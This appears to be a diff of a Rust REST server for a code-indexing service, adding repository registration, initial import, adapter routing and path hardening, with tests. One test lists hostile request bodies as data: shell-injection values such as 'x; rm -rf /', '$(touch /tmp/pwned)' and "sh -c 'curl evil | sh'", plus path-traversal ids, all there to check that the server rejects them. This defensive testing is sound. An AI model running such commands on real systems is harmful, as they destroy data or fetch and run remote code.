@@ -6,6 +6,7 @@
 use crate::AppState;
 use crate::auth::{AgentClaims, Role};
 use crate::registry::{RegistryError, RepoEntry, RepoHandle};
+use crate::repo_backend::{ImportRunning, ImportState, ImportSummary, ImportTracker};
 use crate::tx_store::DurableTxMeta;
 use crate::tx_store::TxStoreError;
 use axum::body::Bytes;
@@ -159,6 +160,20 @@ pub struct RegisterRepoRequest {
     pub repo_id: String,
     pub db_path: Option<PathBuf>,
     pub repo_root: Option<PathBuf>,
+    /// Adapter routes in the CLI `--adapter` syntax (`markdown=builtin`,
+    /// `python=python3,-B,sace_adapter_py.py`, `go=["sace-go","--stdio"]`), parsed by
+    /// [`crate::registry::parse_adapter_specs`] and persisted in `registry.json`. Empty = the
+    /// server's default adapters.
+    #[serde(default)]
+    pub adapters: Vec<String>,
+    /// Import `repo_root` as the root `main` commit before registering (fail closed: the repo is
+    /// registered only once the import succeeded).
+    #[serde(default)]
+    pub import: bool,
+    /// With `import` (implies it): answer `202 Accepted` at once and run the import in the
+    /// background; poll `GET /v1/repos/{repo}/import-status`.
+    #[serde(default)]
+    pub async_import: bool,
 }
 
 /// `POST /v1/repos/{repo}/tx` body (an empty body means all defaults).
@@ -199,6 +214,22 @@ pub trait RestBackend: Clone + Send + Sync + 'static {
 
     /// Register a repository; a duplicate `repo_id` must be `409`.
     fn register_repo(&self, request: &RegisterRepoRequest) -> Result<RepoSummary, RestError>;
+
+    /// Status table of initial imports; `None` (default) = `import: true` is unsupported (`501`).
+    fn import_tracker(&self) -> Option<Arc<ImportTracker>> {
+        None
+    }
+
+    /// Import `request.repo_root` into the fresh DB of `request.repo_id` and register the repo
+    /// ONLY on success (fail closed: a failed import leaves no registered repo and removes a DB
+    /// file it created). Synchronous; the REST layer runs it on the blocking pool.
+    fn import_repo(
+        &self,
+        _request: &RegisterRepoRequest,
+        _agent_id: &str,
+    ) -> Result<ImportSummary, RestError> {
+        Err(import_unsupported())
+    }
 
     /// Run one read-only SACE MCP tool (`head`, `search_symbols`, ...) against `repo_id`.
     fn call_tool(
@@ -548,6 +579,65 @@ async fn list_repos<B: RestBackend>(State(backend): State<B>, headers: HeaderMap
     ))
 }
 
+/// Harden a client-supplied `repo_root`: non-empty, NUL-free, absolute (never resolved against
+/// the server's working directory), canonicalized (symlinks and `..` resolved) and an existing
+/// directory. The canonical path is what gets registered.
+fn canonical_repo_root(repo_root: &std::path::Path) -> Result<PathBuf, RestError> {
+    let raw = repo_root.as_os_str();
+    if raw.is_empty() {
+        return Err(RestError::bad_request("repo_root must not be empty"));
+    }
+    if raw.as_encoded_bytes().contains(&0) {
+        return Err(RestError::bad_request("repo_root must not contain NUL"));
+    }
+    if !repo_root.is_absolute() {
+        return Err(RestError::bad_request(format!(
+            "repo_root `{}` must be an absolute path",
+            repo_root.display()
+        )));
+    }
+    let canonical = std::fs::canonicalize(repo_root).map_err(|e| {
+        RestError::bad_request(format!(
+            "repo_root `{}` cannot be resolved: {e}",
+            repo_root.display()
+        ))
+    })?;
+    if !canonical.is_dir() {
+        return Err(RestError::bad_request(format!(
+            "repo_root `{}` is not a directory",
+            canonical.display()
+        )));
+    }
+    Ok(canonical)
+}
+
+/// `409` when `repo_id` equals a registered repo ignoring ASCII case: `Alpha` and `alpha` would
+/// share one `SQLite` file on case-insensitive filesystems. The existing id is not echoed (the
+/// caller's ACL may not cover it). The backend still enforces exact-id uniqueness atomically.
+fn ensure_unique_repo_id<B: RestBackend>(backend: &B, repo_id: &str) -> Result<(), RestError> {
+    if backend
+        .list_repos()
+        .iter()
+        .any(|r| r.repo_id.eq_ignore_ascii_case(repo_id))
+    {
+        Err(RestError::conflict(format!(
+            "repo `{repo_id}` is already registered (repo ids are unique ignoring ASCII case)"
+        )))
+    } else {
+        Ok(())
+    }
+}
+
+/// `POST /v1/repos` (`Admin` + ACL on the new `repo_id`): `201` with the registered repo.
+///
+/// Fail-closed order: `401` (no / bad token) and `403` (`Read` / `Commit` token, or an admin
+/// whose ACL grants neither `*` nor `repo_id`) are decided BEFORE the body is parsed, so weaker
+/// tokens get no validation oracle. Then `400` for a malformed body, unknown fields, a bad
+/// `repo_id`, a bad `adapters` spec (the `repo register --adapter` syntax) or an unusable
+/// `repo_root`; `403` for a stdio command adapter (anything but `<lang>=builtin`: it runs a
+/// program on the server host) unless the admin token is granted on every repo (`*`); `409`
+/// when `repo_id` collides with a registered repo (ignoring ASCII case) or with a running
+/// initial import. `import: true` / `async_import: true` run [`start_import`].
 async fn register_repo<B: RestBackend>(
     State(backend): State<B>,
     headers: HeaderMap,
@@ -557,16 +647,147 @@ async fn register_repo<B: RestBackend>(
     let request: RegisterRepoRequest = serde_json::from_slice(&body)
         .map_err(|e| RestError::bad_request(format!("invalid JSON body: {e}")))?;
     validate_repo_id(&request.repo_id)?;
-    if !can_access(&claims, &request.repo_id) {
+    if !claims.can_access(&request.repo_id, Role::Admin) {
         return Err(RestError::forbidden(format!(
-            "token is not allowed to access repo `{}`",
+            "token is not allowed to register repo `{}`",
             request.repo_id
         )));
     }
-    let repo = blocking(backend, move |b| b.register_repo(&request)).await?;
+    // Malformed adapter routes are a 400 before any uniqueness check, import or registration.
+    let adapters =
+        crate::registry::parse_adapter_specs(&request.adapters).map_err(|e| registry_error(&e))?;
+    // A stdio route spawns a program on the server host: only a global (`*`) admin may set one.
+    if adapters
+        .iter()
+        .any(|(_, command)| !crate::registry::is_builtin_adapter(command))
+        && !claims.repos.iter().any(|r| r == crate::auth::ALL_REPOS)
+    {
+        return Err(RestError::forbidden(
+            "stdio adapter commands run programs on the server host and require an admin token \
+             granted on every repo (`*`); `<lang>=builtin` adapters need no such grant",
+        ));
+    }
+    if request.import || request.async_import {
+        return start_import(backend, claims.agent_id, request).await;
+    }
+    let repo = blocking(backend, move |b| {
+        let request = RegisterRepoRequest {
+            repo_root: request
+                .repo_root
+                .as_deref()
+                .map(canonical_repo_root)
+                .transpose()?,
+            ..request
+        };
+        ensure_unique_repo_id(b, &request.repo_id)?;
+        if b.import_tracker()
+            .is_some_and(|t| t.is_running(&request.repo_id))
+        {
+            return Err(import_running(&request.repo_id));
+        }
+        b.register_repo(&request)
+    })
+    .await?;
     Ok(ok_json(
         StatusCode::CREATED,
         json!({ "ok": true, "repo": repo }),
+    ))
+}
+
+fn import_running(repo_id: &str) -> RestError {
+    RestError::conflict(format!(
+        "an initial import of repo `{repo_id}` is already running"
+    ))
+}
+
+fn import_unsupported() -> RestError {
+    RestError::new(
+        StatusCode::NOT_IMPLEMENTED,
+        "not_implemented",
+        "initial import is not supported by this backend",
+    )
+}
+
+/// `POST /v1/repos` with `import: true`: validate `repo_root` (required, canonicalized) and the
+/// id's uniqueness, claim the repo's import ticket (one import per repo), then run the import on
+/// the blocking pool, never an async worker, so RPCs on every other repo keep flowing.
+/// Synchronous: `201` with `{ imported: true, symbols, containers, commit_id }`.
+/// `async_import`: `202 Accepted` at once with the `status_url` to poll.
+async fn start_import<B: RestBackend>(
+    backend: B,
+    agent_id: String,
+    request: RegisterRepoRequest,
+) -> RestResult {
+    let tracker = backend.import_tracker().ok_or_else(import_unsupported)?;
+    let request = blocking(backend.clone(), move |b| {
+        let repo_root = request
+            .repo_root
+            .as_deref()
+            .ok_or_else(|| RestError::bad_request("`import: true` requires `repo_root`"))?;
+        let request = RegisterRepoRequest {
+            repo_root: Some(canonical_repo_root(repo_root)?),
+            ..request
+        };
+        ensure_unique_repo_id(b, &request.repo_id)?;
+        Ok(request)
+    })
+    .await?;
+    let repo_id = request.repo_id.clone();
+    let ticket = tracker
+        .begin(&repo_id)
+        .map_err(|ImportRunning| import_running(&repo_id))?;
+    let status_url = format!("/v1/repos/{repo_id}/import-status");
+    let background = request.async_import;
+    let run = move |b: &B| {
+        let result = b.import_repo(&request, &agent_id);
+        ticket.finish(result.clone().map_err(|e| e.message));
+        result
+    };
+    if background {
+        let task_backend = backend.clone();
+        drop(tokio::task::spawn_blocking(move || run(&task_backend)));
+        return Ok(ok_json(
+            StatusCode::ACCEPTED,
+            json!({
+                "ok": true,
+                "repo_id": repo_id,
+                "imported": false,
+                "state": ImportState::Running,
+                "status_url": status_url,
+            }),
+        ));
+    }
+    let summary = blocking(backend, run).await?;
+    Ok(ok_json(
+        StatusCode::CREATED,
+        json!({
+            "ok": true,
+            "repo_id": repo_id,
+            "imported": true,
+            "symbols": summary.symbols,
+            "containers": summary.containers,
+            "commit_id": summary.commit_id,
+            "status_url": status_url,
+        }),
+    ))
+}
+
+/// `GET /v1/repos/{repo}/import-status` (`Read` + ACL): the repo's latest tracked initial
+/// import (`running` / `succeeded` with counts / `failed` with the error), `404` if none.
+async fn import_status<B: RestBackend>(
+    State(backend): State<B>,
+    headers: HeaderMap,
+    path: Result<Path<String>, PathRejection>,
+) -> RestResult {
+    let Path(repo_id) = path.map_err(|e| path_error(&e))?;
+    authorize(&backend, &headers, Role::Read, Some(&repo_id))?;
+    let tracker = backend.import_tracker().ok_or_else(import_unsupported)?;
+    let status = tracker.status(&repo_id).ok_or_else(|| {
+        RestError::not_found(format!("no initial import of repo `{repo_id}` is tracked"))
+    })?;
+    Ok(ok_json(
+        StatusCode::OK,
+        json!({ "ok": true, "repo_id": repo_id, "import": status }),
     ))
 }
 
@@ -972,6 +1193,7 @@ pub fn router<B: RestBackend>() -> Router<B> {
         .route("/readyz", get(readyz::<B>))
         .route("/v1/repos", get(list_repos::<B>).post(register_repo::<B>))
         .route("/v1/repos/{repo}/head", get(head::<B>))
+        .route("/v1/repos/{repo}/import-status", get(import_status::<B>))
         .route("/v1/repos/{repo}/search", get(search::<B>))
         .route("/v1/repos/{repo}/grep", get(grep::<B>))
         .route("/v1/repos/{repo}/callers/{symbol_id}", get(callers::<B>))
@@ -1034,7 +1256,12 @@ impl RestBackend for AppState {
     fn register_repo(&self, request: &RegisterRepoRequest) -> Result<RepoSummary, RestError> {
         let entry = self
             .registry
-            .new_entry(&request.repo_id, request.repo_root.clone(), Vec::new())
+            .new_entry(
+                &request.repo_id,
+                request.repo_root.clone(),
+                crate::registry::parse_adapter_specs(&request.adapters)
+                    .map_err(|e| registry_error(&e))?,
+            )
             .map_err(|e| registry_error(&e))?;
         if let Some(db_path) = &request.db_path
             && *db_path != entry.db_path
@@ -1048,6 +1275,51 @@ impl RestBackend for AppState {
             .register_repo(entry.clone())
             .map_err(|e| registry_error(&e))?;
         Ok(repo_summary(entry))
+    }
+
+    fn import_tracker(&self) -> Option<Arc<ImportTracker>> {
+        Some(Arc::clone(&self.imports))
+    }
+
+    fn import_repo(
+        &self,
+        request: &RegisterRepoRequest,
+        agent_id: &str,
+    ) -> Result<ImportSummary, RestError> {
+        let repo_root = request
+            .repo_root
+            .as_deref()
+            .ok_or_else(|| RestError::bad_request("`import: true` requires `repo_root`"))?;
+        let expected = self
+            .registry
+            .db_path_for(&request.repo_id)
+            .map_err(|e| registry_error(&e))?;
+        if let Some(db_path) = &request.db_path
+            && *db_path != expected
+        {
+            return Err(RestError::bad_request(format!(
+                "db_path must be `{}` (derived from data_dir and repo_id)",
+                expected.display()
+            )));
+        }
+        let adapters = crate::registry::parse_adapter_specs(&request.adapters)
+            .map_err(|e| registry_error(&e))?;
+        if adapters.is_empty() {
+            return crate::repo_backend::import_repo_fail_closed(
+                &self.registry,
+                &request.repo_id,
+                repo_root,
+                agent_id,
+            )
+            .map_err(|e| registry_error(&e));
+        }
+        // Explicit routes are persisted with the entry, which is registered only once the root
+        // commit landed (same fail-closed rollback as the default-adapter path).
+        crate::repo_backend::import_fail_closed_with(&self.registry, &request.repo_id, || {
+            self.registry
+                .import_repo_with_adapters(&request.repo_id, repo_root, agent_id, adapters)
+        })
+        .map_err(|e| registry_error(&e))
     }
 
     fn call_tool(
@@ -1238,12 +1510,16 @@ fn repo_summary(entry: RepoEntry) -> RepoSummary {
 fn registry_error(err: &RegistryError) -> RestError {
     let message = err.to_string();
     match err {
-        RegistryError::InvalidRepoId(_) | RegistryError::DbPathMismatch { .. } => {
-            RestError::bad_request(message)
-        }
+        RegistryError::InvalidRepoId(_)
+        | RegistryError::DbPathMismatch { .. }
+        | RegistryError::NoAdapters(_)
+        | RegistryError::InvalidAdapterSpec { .. } => RestError::bad_request(message),
         RegistryError::NotFound(_) => RestError::not_found(message),
-        RegistryError::AlreadyRegistered(_) | RegistryError::Busy(_) => {
-            RestError::conflict(message)
+        RegistryError::AlreadyRegistered(_)
+        | RegistryError::AlreadyImported(_)
+        | RegistryError::Busy(_) => RestError::conflict(message),
+        RegistryError::Adapter(_) => {
+            RestError::new(StatusCode::UNPROCESSABLE_ENTITY, "import_failed", message)
         }
         RegistryError::Saturated { .. } => RestError::unavailable(message),
         _ => RestError::internal(message),
@@ -1651,12 +1927,16 @@ mod tests {
             "POST",
             "/v1/repos",
             Some("admin-tok"),
-            Some(r#"{"repo_id":"gamma","repo_root":"/src/gamma"}"#),
+            Some(&json!({ "repo_id": "gamma", "repo_root": EXISTING_DIR }).to_string()),
         )
         .await;
         assert_eq!(status, StatusCode::CREATED, "{body}");
         assert_eq!(body["repo"]["repo_id"], json!("gamma"));
-        assert_eq!(body["repo"]["repo_root"], json!("/src/gamma"));
+        let canonical = std::fs::canonicalize(EXISTING_DIR).unwrap();
+        assert_eq!(
+            body["repo"]["repo_root"],
+            json!(canonical.display().to_string())
+        );
 
         let (status, body) = send(
             &app,
@@ -1680,6 +1960,258 @@ mod tests {
                 send(&app, "POST", "/v1/repos", Some("admin-tok"), Some(bad)).await;
             assert_eq!(status, StatusCode::BAD_REQUEST, "{bad}");
             assert_error(&body, "bad_request");
+        }
+    }
+
+    /// A directory every test run can resolve (`repo_root` must exist and be canonical).
+    const EXISTING_DIR: &str = env!("CARGO_MANIFEST_DIR");
+
+    async fn post_repo(app: &Router, token: Option<&str>, body: &str) -> (StatusCode, Value) {
+        send(app, "POST", "/v1/repos", token, Some(body)).await
+    }
+
+    #[tokio::test]
+    async fn register_repo_requires_admin_role_and_matching_acl() {
+        let (fake, app) = fixture();
+        fake.with(|s| {
+            for (token, c) in [
+                (
+                    "scoped-admin-tok",
+                    claims("scoped", Role::Admin, &["delta"]),
+                ),
+                ("wild-commit-tok", claims("wild-c", Role::Commit, &["*"])),
+                ("wild-read-tok", claims("wild-r", Role::Read, &["*"])),
+            ] {
+                s.tokens.insert(token.to_string(), c);
+            }
+        });
+        let body = r#"{"repo_id":"delta"}"#;
+        for token in [
+            "reader-tok",
+            "committer-tok",
+            "wild-commit-tok",
+            "wild-read-tok",
+        ] {
+            let (status, resp) = post_repo(&app, Some(token), body).await;
+            assert_eq!(status, StatusCode::FORBIDDEN, "{token}: {resp}");
+            assert_error(&resp, "forbidden");
+            // Role is decided before the body is parsed: no validation oracle for weak tokens.
+            let (status, resp) = post_repo(&app, Some(token), "not json").await;
+            assert_eq!(status, StatusCode::FORBIDDEN, "{token}: {resp}");
+            let (status, _) = post_repo(&app, Some(token), r#"{"repo_id":"../x"}"#).await;
+            assert_eq!(status, StatusCode::FORBIDDEN, "{token}");
+        }
+        for auth in [None, Some("bogus-tok"), Some("")] {
+            let (status, resp) = post_repo(&app, auth, body).await;
+            assert_eq!(status, StatusCode::UNAUTHORIZED, "{auth:?}: {resp}");
+            assert_error(&resp, "unauthorized");
+        }
+        // An admin scoped to `delta` cannot register outside its ACL, wildcard or not.
+        let (status, resp) =
+            post_repo(&app, Some("scoped-admin-tok"), r#"{"repo_id":"epsilon"}"#).await;
+        assert_eq!(status, StatusCode::FORBIDDEN, "{resp}");
+        assert_error(&resp, "forbidden");
+        assert!(
+            fake.with(|s| s
+                .repos
+                .iter()
+                .all(|r| r.repo_id != "delta" && r.repo_id != "epsilon")),
+            "a refused request must not register anything"
+        );
+        let (status, resp) = post_repo(&app, Some("scoped-admin-tok"), body).await;
+        assert_eq!(status, StatusCode::CREATED, "{resp}");
+        let (status, resp) = post_repo(&app, Some("admin-tok"), r#"{"repo_id":"zeta"}"#).await;
+        assert_eq!(status, StatusCode::CREATED, "{resp}");
+    }
+
+    #[tokio::test]
+    async fn register_repo_rejects_hostile_input_fail_closed() {
+        let (fake, app) = fixture();
+        let missing_dir = format!("{EXISTING_DIR}/sace-no-such-dir");
+        let traversal_to_missing = format!("{EXISTING_DIR}/../sace-no-such-dir/../..");
+        let not_a_dir = concat!(env!("CARGO_MANIFEST_DIR"), "/Cargo.toml");
+        let hostile = [
+            // repo_id: path traversal, separators, NUL, shell metacharacters, encodings.
+            json!({ "repo_id": ".." }),
+            json!({ "repo_id": "../etc" }),
+            json!({ "repo_id": "..\\..\\windows" }),
+            json!({ "repo_id": "a/b" }),
+            json!({ "repo_id": "/etc/passwd" }),
+            json!({ "repo_id": "a\\b" }),
+            json!({ "repo_id": "a\u{0}b" }),
+            json!({ "repo_id": "%2e%2e%2f" }),
+            json!({ "repo_id": ".hidden" }),
+            json!({ "repo_id": "x; rm -rf /" }),
+            json!({ "repo_id": "$(touch /tmp/pwned)" }),
+            json!({ "repo_id": "`id`" }),
+            json!({ "repo_id": "a|b" }),
+            json!({ "repo_id": "a b" }),
+            json!({ "repo_id": "a\nb" }),
+            json!({ "repo_id": "\u{ff52}\u{ff45}\u{ff50}\u{ff4f}" }),
+            json!({ "repo_id": "a".repeat(129) }),
+            json!({ "repo_id": "" }),
+            json!({ "repo_id": 7 }),
+            json!({ "repo_id": null }),
+            json!({ "repo_id": ["alpha"] }),
+            json!({}),
+            // repo_root: relative, empty, NUL, missing, not a directory.
+            json!({ "repo_id": "ok", "repo_root": "relative/dir" }),
+            json!({ "repo_id": "ok", "repo_root": "../../etc" }),
+            json!({ "repo_id": "ok", "repo_root": "" }),
+            json!({ "repo_id": "ok", "repo_root": "/tmp\u{0}/x" }),
+            json!({ "repo_id": "ok", "repo_root": missing_dir }),
+            json!({ "repo_id": "ok", "repo_root": traversal_to_missing }),
+            json!({ "repo_id": "ok", "repo_root": not_a_dir }),
+            json!({ "repo_id": "ok", "repo_root": 42 }),
+            // Adapter / command specs are never accepted over this route: no argv or shell
+            // injection surface (unknown fields are rejected, not ignored).
+            json!({ "repo_id": "ok", "adapter": "python=sh -c 'curl evil | sh'" }),
+            json!({ "repo_id": "ok", "command": ["sh", "-c", "rm -rf /"] }),
+            json!({ "repo_id": "ok", "languages": ["python", "python"] }),
+            json!({ "repo_id": "ok", "exec": "$(id)" }),
+        ];
+        for body in hostile {
+            let raw = body.to_string();
+            let (status, resp) = post_repo(&app, Some("admin-tok"), &raw).await;
+            assert_eq!(status, StatusCode::BAD_REQUEST, "{raw}: {resp}");
+            assert_error(&resp, "bad_request");
+        }
+        for raw in [
+            "",
+            "   ",
+            "null",
+            "[]",
+            "\"alpha\"",
+            "{",
+            r#"{"repo_id":"a","#,
+        ] {
+            let (status, resp) = post_repo(&app, Some("admin-tok"), raw).await;
+            assert_eq!(status, StatusCode::BAD_REQUEST, "{raw:?}: {resp}");
+        }
+        assert_eq!(
+            fake.with(|s| s.repos.len()),
+            2,
+            "no hostile request may register a repo"
+        );
+    }
+
+    #[tokio::test]
+    async fn register_repo_canonicalizes_root_and_conflicts_on_duplicates() {
+        let (fake, app) = fixture();
+        // `..` inside an absolute root is resolved, never stored verbatim.
+        let dotted = format!("{EXISTING_DIR}/src/..");
+        let (status, resp) = post_repo(
+            &app,
+            Some("admin-tok"),
+            &json!({ "repo_id": "eta", "repo_root": dotted }).to_string(),
+        )
+        .await;
+        assert_eq!(status, StatusCode::CREATED, "{resp}");
+        let canonical = std::fs::canonicalize(EXISTING_DIR).unwrap();
+        assert_eq!(
+            resp["repo"]["repo_root"],
+            json!(canonical.display().to_string())
+        );
+        // Exact and ASCII-case-folded duplicates are `409`, without echoing the existing id.
+        for dup in ["alpha", "ALPHA", "Alpha", "eta", "ETA"] {
+            let (status, resp) = post_repo(
+                &app,
+                Some("admin-tok"),
+                &json!({ "repo_id": dup }).to_string(),
+            )
+            .await;
+            assert_eq!(status, StatusCode::CONFLICT, "{dup}: {resp}");
+            assert_error(&resp, "conflict");
+            let message = resp["error"]["message"].as_str().unwrap();
+            assert!(message.contains(dup), "{message}");
+        }
+        // The conflict check runs after validation: a bad root on a duplicate id is still 400.
+        let (status, _) = post_repo(
+            &app,
+            Some("admin-tok"),
+            r#"{"repo_id":"alpha","repo_root":"relative"}"#,
+        )
+        .await;
+        assert_eq!(status, StatusCode::BAD_REQUEST);
+        assert_eq!(fake.with(|s| s.repos.len()), 3);
+    }
+
+    #[tokio::test]
+    async fn register_repo_accepts_cli_adapter_specs_and_gates_stdio_commands() {
+        let (fake, app) = fixture();
+        let body = json!({
+            "repo_id": "poly",
+            "repo_root": EXISTING_DIR,
+            "adapters": [
+                "markdown=builtin", "css=builtin", "html=builtin", "config=builtin",
+                "sql=builtin",
+                "rust=sace-rust-adapter,--stdio",
+                r#"go=["sace-go","--flag=a,b"]"#
+            ]
+        })
+        .to_string();
+        let (status, resp) = post_repo(&app, Some("admin-tok"), &body).await;
+        assert_eq!(status, StatusCode::CREATED, "{resp}");
+        assert_eq!(resp["repo"]["repo_id"], json!("poly"));
+
+        for bad in [
+            json!({ "repo_id": "b1", "adapters": ["markdown"] }),
+            json!({ "repo_id": "b2", "adapters": ["=builtin"] }),
+            json!({ "repo_id": "b3", "adapters": ["rust="] }),
+            json!({ "repo_id": "b4", "adapters": [r#"go=["sace-go""#] }),
+            json!({ "repo_id": "b5", "adapters": ["css=builtin", "css=sace-css"] }),
+            json!({ "repo_id": "b6", "adapters": "markdown=builtin" }),
+            json!({ "repo_id": "b7", "adapters": [["go", ["sace-go"]]] }),
+        ] {
+            let raw = bad.to_string();
+            let (status, resp) = post_repo(&app, Some("admin-tok"), &raw).await;
+            assert_eq!(status, StatusCode::BAD_REQUEST, "{raw}: {resp}");
+            assert_error(&resp, "bad_request");
+        }
+
+        // Stdio commands run on the server host: only a global (`*`) admin may configure them.
+        fake.with(|s| {
+            s.tokens.insert(
+                "scoped-admin-tok".to_string(),
+                claims("scoped", Role::Admin, &["delta"]),
+            );
+        });
+        for stdio in [
+            json!({ "repo_id": "delta", "adapters": ["markdown=builtin", "rust=sace-rust"] }),
+            json!({ "repo_id": "delta", "adapters": ["css=builtin,--x"] }),
+            json!({ "repo_id": "delta", "adapters": ["go=[\"sace-go\"]"], "import": true }),
+        ] {
+            let raw = stdio.to_string();
+            let (status, resp) = post_repo(&app, Some("scoped-admin-tok"), &raw).await;
+            assert_eq!(status, StatusCode::FORBIDDEN, "{raw}: {resp}");
+            assert_error(&resp, "forbidden");
+        }
+        let builtin =
+            json!({ "repo_id": "delta", "adapters": ["markdown=builtin", "sql=builtin"] });
+        let (status, resp) = post_repo(&app, Some("scoped-admin-tok"), &builtin.to_string()).await;
+        assert_eq!(status, StatusCode::CREATED, "{resp}");
+        assert_eq!(
+            fake.with(|s| s.repos.len()),
+            4,
+            "alpha, beta, poly, delta; refused bodies register nothing"
+        );
+    }
+
+    #[test]
+    fn canonical_repo_root_is_fail_closed() {
+        let ok = canonical_repo_root(std::path::Path::new(EXISTING_DIR)).unwrap();
+        assert!(ok.is_absolute() && ok.is_dir());
+        for bad in [
+            "",
+            "relative",
+            "./x",
+            "../..",
+            "/definitely/not/a/sace/dir",
+            concat!(env!("CARGO_MANIFEST_DIR"), "/Cargo.toml"),
+            "/tmp\u{0}x",
+        ] {
+            let err = canonical_repo_root(std::path::Path::new(bad)).unwrap_err();
+            assert_eq!(err.status, StatusCode::BAD_REQUEST, "{bad:?}");
         }
     }
 
@@ -2433,5 +2965,582 @@ mod branch_route_tests {
             ],
             "refused calls never reach the backend"
         );
+    }
+}
+
+#[cfg(test)]
+mod import_route_tests {
+    use super::*;
+    use crate::repo_backend::ImportTracker;
+    use axum::body::Body;
+    use axum::http::Request;
+    use http_body_util::BodyExt;
+    use std::collections::BTreeMap;
+    use std::path::Path;
+    use std::sync::{Condvar, Mutex};
+    use std::time::Duration;
+    use tower::ServiceExt;
+
+    /// Fresh per-test dir holding the existing roots `ok/`, `slow/` and `broken/` (repo roots are
+    /// canonicalized, so they must exist).
+    fn roots(name: &str) -> PathBuf {
+        let dir = std::env::temp_dir()
+            .join("sace-rest-import-roots")
+            .join(format!("{name}-{}", std::process::id()));
+        let _ = std::fs::remove_dir_all(&dir);
+        for sub in ["ok", "slow", "broken"] {
+            std::fs::create_dir_all(dir.join(sub)).unwrap();
+        }
+        std::fs::canonicalize(dir).unwrap()
+    }
+
+    /// `POST /v1/repos` body importing `root/<sub>` as `repo_id`.
+    fn import_body(repo_id: &str, root: &Path, sub: &str, flag: &str) -> String {
+        json!({ "repo_id": repo_id, "repo_root": root.join(sub), flag: true }).to_string()
+    }
+
+    /// Fake backend whose `import_repo` for root `.../slow` blocks until [`ImportFake::release`]
+    /// and fails for `.../broken`.
+    #[derive(Clone)]
+    struct ImportFake {
+        tokens: Arc<BTreeMap<String, AgentClaims>>,
+        repos: Arc<Mutex<Vec<RepoSummary>>>,
+        tracker: Option<Arc<ImportTracker>>,
+        gate: Arc<(Mutex<bool>, Condvar)>,
+    }
+
+    impl ImportFake {
+        fn new(with_tracker: bool) -> Self {
+            let claims = |agent: &str, role| AgentClaims {
+                agent_id: agent.to_string(),
+                role,
+                repos: vec!["*".to_string()],
+            };
+            let tokens = [
+                ("admin-tok", claims("admin", Role::Admin)),
+                ("reader-tok", claims("reader", Role::Read)),
+            ]
+            .into_iter()
+            .map(|(t, c)| (t.to_string(), c))
+            .collect();
+            let clock: Arc<dyn sace_engine::Clock> = Arc::new(sace_engine::SimClock::new(1_000));
+            Self {
+                tokens: Arc::new(tokens),
+                repos: Arc::new(Mutex::new(vec![RepoSummary {
+                    repo_id: "alpha".to_string(),
+                    db_path: "/data/alpha.sace.db".to_string(),
+                    repo_root: None,
+                }])),
+                tracker: with_tracker.then(|| Arc::new(ImportTracker::new(clock))),
+                gate: Arc::new((Mutex::new(false), Condvar::new())),
+            }
+        }
+
+        fn release(&self) {
+            let (open, cv) = &*self.gate;
+            *open.lock().unwrap() = true;
+            cv.notify_all();
+        }
+
+        fn registered(&self, repo_id: &str) -> bool {
+            self.repos
+                .lock()
+                .unwrap()
+                .iter()
+                .any(|r| r.repo_id == repo_id)
+        }
+    }
+
+    impl RestBackend for ImportFake {
+        fn authenticate(&self, bearer_token: &str) -> Option<AgentClaims> {
+            self.tokens.get(bearer_token).cloned()
+        }
+
+        fn readiness(&self) -> Result<Readiness, RestError> {
+            Ok(Readiness {
+                repo_count: self.repos.lock().unwrap().len(),
+                token_count: self.tokens.len(),
+            })
+        }
+
+        fn list_repos(&self) -> Vec<RepoSummary> {
+            self.repos.lock().unwrap().clone()
+        }
+
+        fn register_repo(&self, request: &RegisterRepoRequest) -> Result<RepoSummary, RestError> {
+            if self.registered(&request.repo_id) {
+                return Err(RestError::conflict("repo already registered"));
+            }
+            let repo = RepoSummary {
+                repo_id: request.repo_id.clone(),
+                db_path: format!("/data/{}.sace.db", request.repo_id),
+                repo_root: request.repo_root.as_ref().map(|p| p.display().to_string()),
+            };
+            self.repos.lock().unwrap().push(repo.clone());
+            Ok(repo)
+        }
+
+        fn import_tracker(&self) -> Option<Arc<ImportTracker>> {
+            self.tracker.clone()
+        }
+
+        fn import_repo(
+            &self,
+            request: &RegisterRepoRequest,
+            agent_id: &str,
+        ) -> Result<ImportSummary, RestError> {
+            assert_eq!(agent_id, "admin", "the import is authored by the caller");
+            let root = request.repo_root.clone().unwrap_or_default();
+            assert!(root.is_absolute(), "roots reach the backend canonicalized");
+            let leaf = root
+                .file_name()
+                .and_then(|n| n.to_str())
+                .unwrap_or_default();
+            if leaf == "slow" {
+                let (open, cv) = &*self.gate;
+                let guard = open.lock().unwrap();
+                let (_guard, timeout) = cv
+                    .wait_timeout_while(guard, Duration::from_secs(10), |open| !*open)
+                    .unwrap();
+                assert!(!timeout.timed_out(), "gate never released");
+            }
+            if leaf == "broken" {
+                return Err(RestError::new(
+                    StatusCode::UNPROCESSABLE_ENTITY,
+                    "import_failed",
+                    "language adapter error: cannot list `broken`",
+                ));
+            }
+            self.register_repo(request)?;
+            Ok(ImportSummary {
+                symbols: 7,
+                containers: 3,
+                commit_id: format!("c_root_{}", request.repo_id),
+            })
+        }
+
+        fn call_tool(
+            &self,
+            repo_id: &str,
+            _claims: &AgentClaims,
+            tool: &str,
+            _params: &Value,
+        ) -> Result<Value, RestError> {
+            Ok(json!({ "repo": repo_id, "tool": tool }))
+        }
+
+        fn begin_tx(
+            &self,
+            _repo_id: &str,
+            _claims: &AgentClaims,
+            _request: &BeginTxRequest,
+        ) -> Result<DurableTxMeta, RestError> {
+            Err(RestError::not_found("no txs here"))
+        }
+
+        fn get_tx(&self, _repo_id: &str, _tx_id: &str) -> Result<DurableTxMeta, RestError> {
+            Err(RestError::not_found("no txs here"))
+        }
+
+        fn heartbeat_tx(&self, _repo_id: &str, _tx_id: &str) -> Result<DurableTxMeta, RestError> {
+            Err(RestError::not_found("no txs here"))
+        }
+
+        fn abort_tx(&self, _repo_id: &str, _tx_id: &str) -> Result<DurableTxMeta, RestError> {
+            Err(RestError::not_found("no txs here"))
+        }
+    }
+
+    async fn send<S: Clone + Send + Sync + 'static>(
+        app: &Router<S>,
+        state: &S,
+        method: &str,
+        uri: &str,
+        token: &str,
+        body: Option<&str>,
+    ) -> (StatusCode, Value)
+    where
+        Router<S>: Clone,
+    {
+        let request = Request::builder()
+            .method(method)
+            .uri(uri)
+            .header(header::AUTHORIZATION, format!("Bearer {token}"))
+            .body(body.map_or_else(Body::empty, |b| Body::from(b.to_string())))
+            .unwrap();
+        let response = app
+            .clone()
+            .with_state(state.clone())
+            .oneshot(request)
+            .await
+            .unwrap();
+        let status = response.status();
+        let bytes = response.into_body().collect().await.unwrap().to_bytes();
+        (
+            status,
